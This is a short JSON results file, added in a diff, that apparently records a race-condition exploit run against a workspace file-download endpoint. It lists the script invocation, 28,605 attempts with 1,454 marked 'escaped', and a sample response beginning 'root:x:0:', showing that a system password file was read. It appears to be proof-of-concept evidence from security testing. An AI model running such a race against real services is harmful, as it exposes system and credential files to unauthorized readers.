@@ -1,0 +1,17 @@
+{
+  "command": "node race-dl3.cjs <workspaceId> <wsp> <out>",
+  "endpoint": "/workspaces/workspace-40ef0240-df93-4906-84a4-8fe60eebb5e1/files/download?path=race.txt",
+  "attempts": 28605,
+  "escaped": 1454,
+  "safe": 2250,
+  "denied": 8041,
+  "missing": 13319,
+  "other": 3541,
+  "sample": {
+    "status": 200,
+    "contentType": "application/octet-stream",
+    "disposition": "attachment; filename=\"race.txt\"; filename*=UTF-8''race.txt",
+    "firstLinePrefix": "root:x:0:",
+    "bytes": 3290
+  }
+}
